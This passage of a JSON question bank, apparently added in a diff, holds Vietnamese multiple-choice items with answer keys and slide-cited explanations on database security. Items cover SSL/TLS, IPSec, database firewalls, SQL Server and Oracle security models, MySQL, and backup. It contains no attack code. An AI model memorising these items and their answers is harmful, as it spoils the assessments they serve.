+    "id": 528,
+    "chapter": "Chương 6",
+    "question": "Khi sử dụng SSL/TLS để bảo vệ dữ liệu trao đổi giữa máy khách và máy chủ CSDL, ... được dùng để mã hóa dữ liệu.",
+    "options": [
+      "khóa công khai",
+      "khóa riêng của máy chủ",
+      "khóa phiên",
+      "hàm băm có khóa"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.43 (GT tr.130): \"Sử dụng hệ khóa công khai để trao đổi khóa phiên; Sử dụng khóa phiên để mã hóa dữ liệu\""
+  },
+  {
+    "id": 529,
+    "chapter": "Chương 6",
+    "question": "IPSec có hai chế độ làm việc là:",
+    "options": [
+      "AH và ESP",
+      "Transport và Tunnel",
+      "Tunnel và ESP",
+      "Transport và Session"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.44: \"Sử dụng IPSec • Tạo đường hầm/kênh giao tiếp an toàn giữa máy chủ và máy khách • Hai chế độ làm việc: Transport / Tunnel • Hai phương thức mã hóa: AH và ESP.\""
+  },
+  {
+    "id": 530,
+    "chapter": "Chương 6",
+    "question": "Mã hóa dữ liệu trên đường truyền chỉ nên áp dụng khi máy khách và máy chủ CSDL ...",
+    "options": [
+      "ở cùng mạng LAN",
+      "không cùng hệ điều hành",
+      "ở cùng một máy chủ vật lý",
+      "không ở cùng mạng LAN"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.44 (GT tr.130): \"Nhược điểm: Giảm hiệu năng hệ thống …; Chỉ nên áp dụng khi máy khách và máy chủ CSDL không ở cùng mạng LAN.\""
+  },
+  {
+    "id": 531,
+    "chapter": "Chương 6",
+    "question": "Nhược điểm chung của TDE và mã hóa dữ liệu sử dụng thiết bị lưu trữ đặc biệt: Nếu người dùng hoặc tin tặc có thể truy cập CSDL, thì hắn ta có thể trích xuất dữ liệu từ CSDL theo cách thông thường → ...",
+    "options": [
+      "không bảo vệ được dữ liệu khỏi bị đánh cắp",
+      "không phát hiện được câu lệnh độc hại",
+      "không bảo vệ được tính toàn vẹn dữ liệu",
+      "không bảo vệ được dữ liệu trên đường truyền"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.42, tr.45 (GT tr.129–130): \"Nếu người dùng hoặc tin tặc có thể truy cập CSDL, thì hắn ta có thể trích xuất dữ liệu từ CSDL theo cách thông thường → không bảo vệ được dữ liệu khỏi bị đánh cắp.\""
+  },
+  {
+    "id": 532,
+    "chapter": "Chương 6",
+    "question": "Hầu hết các chuỗi kết nối CSDL được lưu trong các file ở dạng ... → có nguy cơ bị tin tặc lạm dụng; cần ... các chuỗi kết nối CSDL để đảm bảo an toàn.",
+    "options": [
+      "nhị phân / mã hóa",
+      "nhị phân / nén",
+      "text / băm",
+      "text / mã hóa"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.46 (GT tr.131): \"Hầu hết các chuỗi kết nối được lưu trong các file ở dạng text → Có nguy cơ bị tin tặc lạm dụng. … Cần mã hóa các chuỗi kết nối CSDL để đảm bảo an toàn.\""
+  },
+  {
+    "id": 533,
+    "chapter": "Chương 6",
+    "question": "Tường lửa CSDL phát hiện câu lệnh độc hại dựa trên ...",
+    "options": [
+      "chữ ký số của câu lệnh",
+      "danh sách người dùng quản trị",
+      "tập các luật/chính sách đã định trước",
+      "logs giao dịch của CSDL"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.47 (GT tr.131): \"Tường lửa CSDL: Giám sát, phân tích các câu lệnh gửi đến CSDL; Nếu phát hiện câu lệnh độc hại → ngăn chặn; Phát hiện dựa trên tập các luật/chính sách đã định trước.\""
+  },
+  {
+    "id": 534,
+    "chapter": "Chương 6",
+    "question": "Nhược điểm của tường lửa CSDL là:",
+    "options": [
+      "Không bảo vệ được dữ liệu khỏi bị đánh cắp",
+      "Làm giảm hiệu năng do phân tích cú pháp câu lệnh SQL và chạy tập luật",
+      "Người sử dụng khó nhớ mật khẩu",
+      "Gây khó khăn cho việc lập chỉ số và tìm kiếm"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.47 (GT tr.131): \"Nhược điểm: Làm giảm hiệu năng, do việc phân tích cú pháp các câu lệnh SQL và chạy các tập luật giám sát tiêu tốn nhiều tài nguyên tính toán.\""
+  },
+  {
+    "id": 535,
+    "chapter": "Chương 6",
+    "question": "Theo mô hình tường lửa CSDL kết hợp Audit Vault trên slide, các hành động mà Database Firewall có thể thực hiện gồm:",
+    "options": [
+      "Allow, Log, Alert, Substitute, Block",
+      "Allow, Log, Alert, Drop, Block",
+      "Allow, Audit, Alert, Substitute, Block",
+      "Allow, Log, Encrypt, Substitute, Block"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.48 (hình): \"Database Firewall: Allow, Log, Alert, Substitute, Block\"; Firewall Events được đưa vào Audit Vault."
+  },
+  {
+    "id": 536,
+    "chapter": "Chương 6",
+    "question": "Ưu điểm của mật khẩu một lần (OTP): an toàn hơn, tránh được tấn công kiểu ... (lấy được mật khẩu dùng lại).",
+    "options": [
+      "brute force",
+      "dictionary",
+      "replay",
+      "man-in-the-middle"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.49: \"Ưu điểm: an toàn hơn, tránh được tấn công kiểu replay (lấy được mật khẩu dùng lại).\""
+  },
+  {
+    "id": 537,
+    "chapter": "Chương 6",
+    "question": "Phương pháp xác thực form, trang web được nêu ở mục \"Một số biện pháp bảo mật CSDL và ứng dụng khác\" là:",
+    "options": [
+      "NTLM",
+      "CAPTCHA",
+      "GSSPLUGIN",
+      "SQLDict"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.50: \"Sử dụng các phương pháp xác thực form, trang web như CAPTCHA\""
+  },
+  {
+    "id": 538,
+    "chapter": "Chương 6",
+    "question": "Thành phần nào của MS SQL Server được slide chú giải là \"Máy chủ liên kết chuỗi\"?",
+    "options": [
+      "Transaction logs",
+      "Disaster recovery",
+      "Backup and Recovery",
+      "Microsoft Cluster Server"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.53: \"Microsoft Cluster Server: Máy chủ liên kết chuỗi; Protocols: Các giao thức; Disaster recovery: Mô hình khôi phục sau thảm họa\""
+  },
+  {
+    "id": 539,
+    "chapter": "Chương 6",
+    "question": "CSDL hệ thống của MS SQL Server chứa các dữ liệu hệ thống, bao gồm tài khoản truy nhập là:",
+    "options": [
+      "Master",
+      "Model",
+      "TempDB",
+      "MSDB"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.54 (GT tr.132): \"Master: Chứa các dữ liệu hệ thống, bao gồm tài khoản truy nhập; MSDB: Chứa các siêu dữ liệu quản lý (Meta data); Model: CSDL mẫu để tạo các CSDL khác; TempDB: Lưu trữ các đối tượng trung gian trong quá trình hoạt động.\""
+  },
+  {
+    "id": 540,
+    "chapter": "Chương 6",
+    "question": "Trong MS SQL Server, các file dữ liệu có phần mở rộng ... và các file logs giao dịch có phần mở rộng ...",
+    "options": [
+      "*.mdf, *.ndf / *.ldf",
+      "*.ldf, *.ndf / *.mdf",
+      "*.mdf, *.ldf / *.ndf",
+      "*.mdf, *.ndf / *.log"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.55 (GT tr.133): \"Các file dữ liệu (*.mdf, *.ndf); Các file logs giao dịch (*.ldf)\""
+  },
+  {
+    "id": 541,
+    "chapter": "Chương 6",
+    "question": "Các mô hình phục hồi của SQL server gồm:",
+    "options": [
+      "Simple, Full, Differential",
+      "Simple, Incremental, Bulked logs",
+      "Full, Differential, Transaction logs",
+      "Simple, Full, Bulked logs"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.57: \"Các mô hình phục hồi của SQL server: Simple (đơn giản); Full (đầy đủ); Bulked logs (Logs theo lô)\""
+  },
+  {
+    "id": 542,
+    "chapter": "Chương 6",
+    "question": "Mô hình phục hồi của SQL server không yêu cầu có sao lưu logs giao dịch và chỉ có thể khôi phục từ bản sao lưu gần nhất là:",
+    "options": [
+      "Differential",
+      "Full",
+      "Simple",
+      "Bulked logs"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.58: \"Simple (đơn giản) • Không yêu cầu có sao lưu logs giao dịch • Các thay đổi từ lần sao lưu gần nhất sẽ không được bảo vệ • Chỉ có thể khôi phục từ bản sao lưu gần nhất.\""
+  },
+  {
+    "id": 543,
+    "chapter": "Chương 6",
+    "question": "Mô hình phục hồi của SQL server có khả năng khôi phục từ một thời điểm cụ thể là:",
+    "options": [
+      "Cả Full và Bulked logs",
+      "Full",
+      "Bulked logs",
+      "Simple"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.59: \"Full (đầy đủ) • Yêu cầu phải có sao lưu logs giao dịch • Có khả năng khôi phục đầy đủ (không mất dữ liệu) • Khả năng khôi phục từ một thời điểm cụ thể.\" SL C6 tr.60: \"Bulked logs … Không có khả năng khôi phục từ một thời điểm cụ thể.\""
+  },
+  {
+    "id": 544,
+    "chapter": "Chương 6",
+    "question": "Trong kiến trúc MS SQL Server, Relational Engine (Mô tơ CSDL quan hệ) là ...",
+    "options": [
+      "Bộ xử lý truy vấn (Query Processor)",
+      "Mô tơ lưu trữ (Storage Engine)",
+      "Bộ đệm dữ liệu (Buffer pool)",
+      "Mô đun giao tiếp với hệ điều hành (SQL OS)"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.62: \"Relational Engine (Mô tơ CSDL quan hệ) ▪ Bộ xử lý truy vấn (Query Processor) ▪ Gồm các thành phần cho phép dịch và thực hiện các câu truy vấn\""
+  },
+  {
+    "id": 545,
+    "chapter": "Chương 6",
+    "question": "SQL OS (Mô đun giao tiếp với hệ điều hành của SQL) gồm các chức năng nào sau đây? (Chọn nhiều đáp án đúng)",
+    "options": [
+      "Memory management",
+      "Buffer pool",
+      "Phát hiện và xử lý Deadlock",
+      "Shared Pool",
+      "Log buffer"
+    ],
+    "answer": [
+      0,
+      1,
+      2,
+      4
+    ],
+    "type": "MSQ",
+    "explanation": "SL C6 tr.64: \"SQL OS (Mô đun giao tiếp với hệ điều hành của SQL) ▪ Memory management ▪ Buffer pool ▪ Log buffer ▪ Phát hiện và xử lý Deadlock ▪ Một số dịch vụ khác\". Shared Pool là thành phần SGA của Oracle (SL C6 tr.75)."
+  },
+  {
+    "id": 546,
+    "chapter": "Chương 6",
+    "question": "Trong mô hình an ninh của SQL Server, quyền (Permissions) trên các đối tượng (Table, view, stored procedure…) được gắn với ...",
+    "options": [
+      "SQL Server Instance",
+      "Role",
+      "Principal",
+      "Client Account"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.65 (hình): \"Client Account → Principal → Role ⇄ Permissions ⇄ Object (Table, view, stored procedure, etc)\". GT tr.133: \"người dùng cơ sở dữ liệu được cấp quyền truy cập vào các đối tượng của cơ sở dữ liệu … thông qua các vai trò (role).\""
+  },
+  {
+    "id": 547,
+    "chapter": "Chương 6",
+    "question": "Trong mô hình an ninh của SQL Server, Server Roles được quản lý bởi CSDL hệ thống:",
+    "options": [
+      "MSDB",
+      "TempDB",
+      "Master",
+      "Model"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.67 (hình: \"SQL Server Instance → Master → Server Roles\"). GT tr.133: \"các vai trò máy chủ (Server roles), quản lý bởi cơ sở dữ liệu hệ thống Master\""
+  },
+  {
+    "id": 548,
+    "chapter": "Chương 6",
+    "question": "Theo mô hình an ninh của SQL Server, các vai trò CSDL (Database roles) gồm:",
+    "options": [
+      "Fixed db roles, Guest role, Public role",
+      "Fixed server roles, User db roles, Public role",
+      "Fixed db roles, User db roles, Admin role",
+      "Fixed db roles, User db roles, Public role"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.67 (hình: User db's → Fixed db Roles, User db Roles, Public Role, Object Permission (Grant, Revoke, Deny)). GT tr.133: \"Các vai trò cơ sở dữ liệu lại chia làm 3 loại: các vai trò cố định (Fixed db roles), các vai trò người dùng (User db roles) và vai trò công cộng (Public role).\""
+  },
+  {
+    "id": 549,
+    "chapter": "Chương 6",
+    "question": "Trong các mức quản lý khóa của SQL Server, Service Master Key (ở SQL Server Level) được mã hóa bởi ...",
+    "options": [
+      "Certificates",
+      "Symmetric Keys",
+      "DPAPI",
+      "Database Master Key"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.68 (hình \"Các mức quản lý khóa của SQL Server\"): \"Windows Level: Service Master Key encrypted with DPAPI → SQL Server Level: Service Master Key → Database Level: Database Master Key → Certificates / Asymmetric Keys → Symmetric Keys → Data\""
+  },
+  {
+    "id": 550,
+    "chapter": "Chương 6",
+    "question": "Máy chủ Oracle (Oracle Server) gồm 2 thành phần:",
+    "options": [
+      "User process và Server process",
+      "SGA và PGA",
+      "Memory structures và Background processes",
+      "Oracle Instance và Oracle Database"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.71 (GT tr.136): \"Máy chủ Oracle (Oracle Server): … Gồm 2 thành phần: • Một tiến trình Oracle (Oracle Instance) • CSDL Oracle (Oracle Database)\""
+  },
+  {
+    "id": 551,
+    "chapter": "Chương 6",
+    "question": "Một tiến trình Oracle (Oracle Instance) là phương tiện để truy nhập CSDL Oracle và thường xuyên mở ...",
+    "options": [
+      "một và chỉ một CSDL",
+      "ít nhất hai CSDL",
+      "một hoặc nhiều CSDL",
+      "nhiều CSDL cùng lúc"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.72 (GT tr.136): \"Một tiến trình Oracle (Oracle Instance): Là phương tiện để truy nhập CSDL Oracle; Thường xuyên mở một và chỉ một CSDL\""
+  },
+  {
+    "id": 552,
+    "chapter": "Chương 6",
+    "question": "CSDL Oracle gồm 3 loại files:",
+    "options": [
+      "File dữ liệu, file cấu hình và file log redo",
+      "File dữ liệu, file điều khiển và file log redo",
+      "File dữ liệu, file log giao dịch và file sao lưu",
+      "File điều khiển, file log undo và file dữ liệu"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.73 (GT tr.137): \"CSDL Oracle: Là một tập các dữ liệu mà được xử lý như các đơn vị; Gồm 3 loại files: File dữ liệu, file điều khiển và file log redo.\""
+  },
+  {
+    "id": 553,
+    "chapter": "Chương 6",
+    "question": "Trong Oracle, vùng bộ nhớ được cấp phát khi tiến trình (instance) được kích hoạt và là một thành phần cơ bản của tiến trình Oracle là:",
+    "options": [
+      "SGA (System Global Area)",
+      "SGA (Shared Global Area)",
+      "PGA (Program Global Area)",
+      "PGA (Process Global Area)"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.74 (GT tr.137): \"SGA (System Global Area): • Được cấp phát khi tiến trình (instance) được kích hoạt • Là một thành phần cơ bản của tiến trình Oracle; PGA (Program Global Area): • Được cấp phát khi máy chủ được kích hoạt.\""
+  },
+  {
+    "id": 554,
+    "chapter": "Chương 6",
+    "question": "SGA (System Global Area) của Oracle gồm một số thành phần:",
+    "options": [
+      "Connection Pool, Database Buffer Cache, Redo Log Buffer",
+      "Shared Pool, Database Buffer Cache, Undo Log Buffer",
+      "Shared Pool, Buffer pool, Log buffer",
+      "Shared Pool, Database Buffer Cache, Redo Log Buffer"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.75: \"SGA (System Global Area): Gồm một số thành phần: Shared Pool; Database Buffer Cache; Redo Log Buffer; Một số cấu trúc bộ nhớ khác.\""
+  },
+  {
+    "id": 555,
+    "chapter": "Chương 6",
+    "question": "Tiến trình Oracle được kích hoạt và kết nối đến Oracle Instance khi người dùng thiết lập 1 phiên làm việc là:",
+    "options": [
+      "Tiến trình người dùng (User process)",
+      "Các tiến trình ngầm (Background processes)",
+      "Tiến trình máy chủ (Server process)",
+      "Tiến trình giám sát (Process Monitor)"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.76 (GT tr.137): \"Tiến trình người dùng (User process): được kích hoạt khi người dùng CSDL tạo kết nối đến máy chủ oracle; Tiến trình máy chủ (Server process): được kích hoạt và kết nối đến Oracle Instance khi người dùng thiết lập 1 phiên làm việc; Các tiến trình ngầm (Background processes): được kích hoạt khi Oracle Instance được kích hoạt.\""
+  },
+  {
+    "id": 556,
+    "chapter": "Chương 6",
+    "question": "Các tiến trình ngầm (Background processes) của Oracle gồm: (Chọn nhiều đáp án đúng)",
+    "options": [
+      "Database Writer (DBWn)",
+      "Log Writer (LGWR)",
+      "Redo Log Buffer",
+      "Checkpoint (CKPT)",
+      "Archiver (ARCn)"
+    ],
+    "answer": [
+      0,
+      1,
+      3,
+      4
+    ],
+    "type": "MSQ",
+    "explanation": "SL C6 tr.77: \"Các tiến trình ngầm (Background processes): Database Writer (DBWn); Log Writer (LGWR); System Monitor (SMON); Process Monitor (PMON); Checkpoint (CKPT); Archiver (ARCn)\". Redo Log Buffer là thành phần của SGA (SL C6 tr.75)."
+  },
+  {
+    "id": 557,
+    "chapter": "Chương 6",
+    "question": "Đâu KHÔNG phải là vấn đề bảo mật CSDL Oracle được liệt kê trong slide?",
+    "options": [
+      "Quyền truy nhập và vai trò",
+      "Mô hình phục hồi Bulked logs",
+      "Quản lý tài khoản",
+      "Truy nhập thông tin phiên người dùng sử dụng ngữ cảnh ứng dụng"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.78: \"Các vấn đề bảo mật CSDL Oracle: Quản lý tài khoản; Xác thực; Quyền truy nhập và vai trò; An toàn ứng dụng; Truy nhập thông tin phiên người dùng sử dụng ngữ cảnh ứng dụng\". Bulked logs là mô hình phục hồi của SQL Server (SL C6 tr.57)."
+  },
+  {
+    "id": 558,
+    "chapter": "Chương 6",
+    "question": "Trong Oracle, truy nhập CSDL theo mức dòng và cột được thực hiện sử dụng ...",
+    "options": [
+      "Data Masking",
+      "CSDL riêng ảo",
+      "Database Vault",
+      "ngữ cảnh ứng dụng"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.79: \"Truy nhập CSDL theo mức dòng và cột sử dụng CSDL riêng ảo • Cho phép tạo các chính sách điều khiển truy cập ở mức dòng và cột dữ liệu;\""
+  },
+  {
+    "id": 559,
+    "chapter": "Chương 6",
+    "question": "CSDL riêng ảo của Oracle tự động thêm mệnh đề ... vào câu lệnh theo chính sách an toàn của CSDL riêng ảo.",
+    "options": [
+      "HAVING",
+      "ORDER BY",
+      "WHERE",
+      "GROUP BY"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.79: \"Tự động thêm mệnh đề WHERE vào câu lệnh theo chính sách an toàn của CSDL riêng ảo;\""
+  },
+  {
+    "id": 560,
+    "chapter": "Chương 6",
+    "question": "Theo slide, các biện pháp bảo mật CSDL Oracle được chia thành các nhóm:",
+    "options": [
+      "Access Control, Backup, Encryption and Masking",
+      "Monitoring, Auditing, Encryption and Masking",
+      "Authentication, Access Control, Encryption",
+      "Monitoring, Access Control, Encryption and Masking"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.80 (hình, GT tr.137): \"Monitoring (Configuration Management, Audit Vault, Total Recall); Access Control (Database Vault, Label Security); Encryption and Masking (Advanced Security, Secure Backup, Data Masking)\""
+  },
+  {
+    "id": 561,
+    "chapter": "Chương 6",
+    "question": "Oracle Advanced Security cung cấp ..., trong đó dữ liệu được mã hóa ở mức CSDL, hoàn toàn trong suốt với người dùng.",
+    "options": [
+      "Transparent Data Encryption",
+      "Oracle Data Masking",
+      "Oracle Database Vault",
+      "Oracle Secure Backup"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.81 (GT tr.138): \"Oracle Advanced Security: Transparent Data Encryption ▪ Dữ liệu được mã hóa ở mức CSDL, hoàn toàn trong suốt với người dùng\""
+  },
+  {
+    "id": 562,
+    "chapter": "Chương 6",
+    "question": "Oracle Secure Backup: Dữ liệu sao lưu được mã hóa và lưu ra ...",
+    "options": [
+      "máy chủ CSDL dự phòng",
+      "Audit Vault",
+      "băng từ hoặc lên các đám mây",
+      "HDD hoặc RAID có hỗ trợ mã hóa"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.82 (GT tr.138): \"Oracle Secure Backup: Dữ liệu sao lưu được mã hóa và lưu ra băng từ hoặc lên các đám mây.\""
+  },
+  {
+    "id": 563,
+    "chapter": "Chương 6",
+    "question": "Biện pháp bảo mật của Oracle trong đó các dữ liệu nhạy cảm được che (mask) trong môi trường phát triển là:",
+    "options": [
+      "Oracle Database Vault",
+      "Secure Change Tracking",
+      "Oracle Label Security",
+      "Oracle Data Masking"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.83 (GT tr.138): \"Oracle Data Masking: Các dữ liệu nhạy cảm được che (mask) trong môi trường phát triển.\""
+  },
+  {
+    "id": 564,
+    "chapter": "Chương 6",
+    "question": "Oracle Database Vault: Phân tách nhiệm vụ và điều khiển hạn chế quyền truy nhập của ...",
+    "options": [
+      "người dùng thông thường",
+      "người dùng đặc quyền",
+      "tiến trình máy chủ",
+      "nhóm phát triển"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.84 (GT tr.138): \"Oracle Database Vault: Phân tách nhiệm vụ và điều khiển hạn chế quyền truy nhập của người dùng đặc quyền.\""
+  },
+  {
+    "id": 565,
+    "chapter": "Chương 6",
+    "question": "Oracle Monitoring & Auditing có chức năng:",
+    "options": [
+      "Giám sát tự động và báo cáo kiểm toán",
+      "Phân loại dữ liệu cho điều khiển truy nhập",
+      "Giám sát an toàn các thay đổi",
+      "Đánh giá các lỗ hổng và cấu hình an toàn"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.86 (GT tr.138): \"Oracle Monitoring & Auditing: Giám sát tự động và báo cáo kiểm toán\". (tr.85: Database Vault – Phân loại dữ liệu cho điều khiển truy nhập; tr.87: Secure Change Tracking – Giám sát an toàn các thay đổi; tr.88: Vulnerability Assessment & Secure Configuration – Đánh giá các lỗ hổng và cấu hình an toàn)"
+  },
+  {
+    "id": 566,
+    "chapter": "Chương 6",
+    "question": "Các thành phần con của Query Engine trong MySQL gồm:",
+    "options": [
+      "SQL Interface, Parser, Optimizer, Caches & Buffers",
+      "SQL Interface, Parser, Optimizer, Storage Engines",
+      "SQL Interface, Query Processor, Optimizer, Buffer pool",
+      "Connectors, Parser, Optimizer, Caches & Buffers"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.91 (GT tr.134): \"Query Engine • SQL Interface • Parser • Optimizer • Caches & Buffers\""
+  },
+  {
+    "id": 567,
+    "chapter": "Chương 6",
+    "question": "Đâu KHÔNG phải là thành phần của MySQL theo slide?",
+    "options": [
+      "Pluggable Storage Engines",
+      "Connection Pool",
+      "Management Services & Utilities",
+      "SQL OS"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.91 (GT tr.134): \"Các thành phần của MySQL: Connectors; Connection Pool; Query Engine …; Pluggable Storage Engines; Files and Logs; Management Services & Utilities\". SQL OS là thành phần của MS SQL Server (SL C6 tr.64)."
+  },
+  {
+    "id": 568,
+    "chapter": "Chương 6",
+    "question": "Mô hình bảo mật của MySQL gồm 4 nhóm biện pháp:",
+    "options": [
+      "Authentication, Authorization, Encryption, Backup & Recovery",
+      "Authentication, Authorization, Encryption, Firewall & Auditing",
+      "Authentication, Access Control, Encryption, Monitoring",
+      "Authentication, Authorization, Masking, Firewall & Auditing"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.92–96; GT tr.134: \"Mô hình bảo mật của MySQL … gồm 4 nhóm biện pháp bảo mật chính: Authentication (Xác thực), Authorization (Trao quyền), Encryption (Mã hóa) và Firewall & Auditing (Tường lửa và kiểm toán).\""
+  },
+  {
+    "id": 569,
+    "chapter": "Chương 6",
+    "question": "Đâu là một nội dung thuộc Authorization (Trao quyền/ủy quyền) trong mô hình an ninh MySQL?",
+    "options": [
+      "Digital Signatures",
+      "Windows AD",
+      "Proxy users",
+      "SSL/TLS"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.94: \"Authorization (Trao quyền/ủy quyền) ▪ Quản lý đặc quyền ▪ Quản trị quyền ▪ Quản lý CSDL và các đối tượng ▪ Proxy users\""
+  },
+  {
+    "id": 570,
+    "chapter": "Chương 6",
+    "question": "Encryption (Mã hóa) trong mô hình an ninh MySQL gồm:",
+    "options": [
+      "IPSec, Public Key, Session Key, Digital Signatures",
+      "SSL/TLS, IPSec, Public Key, Private Key",
+      "SSL/TLS, Public Key, Private Key, Proxy users",
+      "SSL/TLS, Public Key, Private Key, Digital Signatures"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.95: \"Encryption (Mã hóa) ▪ SSL/TLS ▪ Public Key ▪ Private Key ▪ Digital Signatures\""
+  },
+  {
+    "id": 571,
+    "chapter": "Chương 6",
+    "question": "Đâu KHÔNG thuộc nhóm Firewall & Auditing (Tường lửa và Kiểm toán) của MySQL?",
+    "options": [
+      "Quản lý đặc quyền",
+      "Giám sát việc tuân thủ chính sách an ninh",
+      "Chặn các mối đe dọa",
+      "Giám sát các hành vi đăng nhập và truy vấn"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.96: \"Firewall & Auditing (Tường lửa và Kiểm toán) ▪ Chặn các mối đe dọa ▪ Kiểm toán ▪ Giám sát việc tuân thủ chính sách an ninh ▪ Giám sát các hành vi đăng nhập và truy vấn.\" Quản lý đặc quyền thuộc Authorization (tr.94)."
+  },
+  {
+    "id": 572,
+    "chapter": "Chương 6",
+    "question": "Trong các mô hình quản lý tài khoản truy nhập trên các DBMS, mô hình nào có ghi chú \"users are always mapped to OS users and / or user groups\"?",
+    "options": [
+      "MySQL",
+      "Oracle",
+      "IBM DB2 LUW",
+      "Microsoft SQL Server"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C6 tr.100 (hình IBM DB2 LUW): \"server users and user groups — ** users are always mapped to OS users and / or user groups\". (Oracle tr.101 và MySQL tr.102 ghi \"server users = database users\")"
+  },
+  {
+    "id": 573,
+    "chapter": "Chương 7",
+    "question": "Sao lưu CSDL (Database backup) là thao tác tạo ... của một phần hoặc toàn bộ CSDL.",
+    "options": [
+      "bản sao",
+      "bản mã hóa",
+      "bản snapshot",
+      "bản ghi log"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.3 (GT tr.142): \"Sao lưu CSDL (Database backup) là thao tác tạo bản sao của một phần hoặc toàn bộ CSDL.\""
+  },
+  {
+    "id": 574,
+    "chapter": "Chương 7",
+    "question": "Bản sao có thể được tạo và lưu trên ... với CSDL hoặc sử dụng một phương tiện lưu trữ riêng (đĩa cứng, băng từ, ổ mạng).",
+    "options": [
+      "cùng hệ thống file",
+      "cùng phương tiện lưu trữ",
+      "cùng hệ quản trị CSDL",
+      "cùng máy chủ CSDL"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.3 (GT tr.142): \"Bản sao có thể được tạo và lưu trên cùng phương tiện lưu trữ với CSDL hoặc sử dụng một phương tiện lưu trữ riêng (đĩa cứng, băng từ, ổ mạng)\""
+  },
+  {
+    "id": 575,
+    "chapter": "Chương 7",
+    "question": "Việc sao lưu CSDL cần được thực hiện định kỳ, theo chu kỳ phù hợp. Đâu KHÔNG phải là yếu tố được nêu cần xem xét khi chọn chu kỳ sao lưu?",
+    "options": [
+      "Kích thước của file log giao dịch",
+      "Yêu cầu đảm bảo an toàn dữ liệu",
+      "Khả năng lưu trữ của phương tiện sao lưu dữ liệu",
+      "Tải lên hệ thống khi thực hiện sao lưu"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.6 (GT tr.142): \"Việc sao lưu CSDL cần được thực hiện định kỳ, theo chu kỳ phù hợp: Yêu cầu đảm bảo an toàn dữ liệu; Khả năng lưu trữ của phương tiện sao lưu dữ liệu; Tải lên hệ thống khi thực hiện sao lưu; Nên xem xét kết hợp giữa backup on-site và off-site.\" (\"khống chế kích thước của file log\" thuộc mục sao lưu log giao dịch, tr.22)"
+  },
+  {
+    "id": 576,
+    "chapter": "Chương 7",
+    "question": "Khi lựa chọn chu kỳ sao lưu CSDL, nên xem xét kết hợp giữa backup ...",
+    "options": [
+      "full và differential",
+      "local và cloud",
+      "on-site và off-site",
+      "online và offline"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.6 (GT tr.142): \"Nên xem xét kết hợp giữa backup on-site và off-site.\""
+  },
+  {
+    "id": 577,
+    "chapter": "Chương 7",
+    "question": "Các sự cố có thể xảy ra với hệ thống máy chủ CSDL và bản thân CSDL có thể được chia thành mấy loại?",
+    "options": [
+      "2",
+      "3",
+      "4",
+      "5"
+    ],
+    "answer": 1,
+    "type": "MCQ",
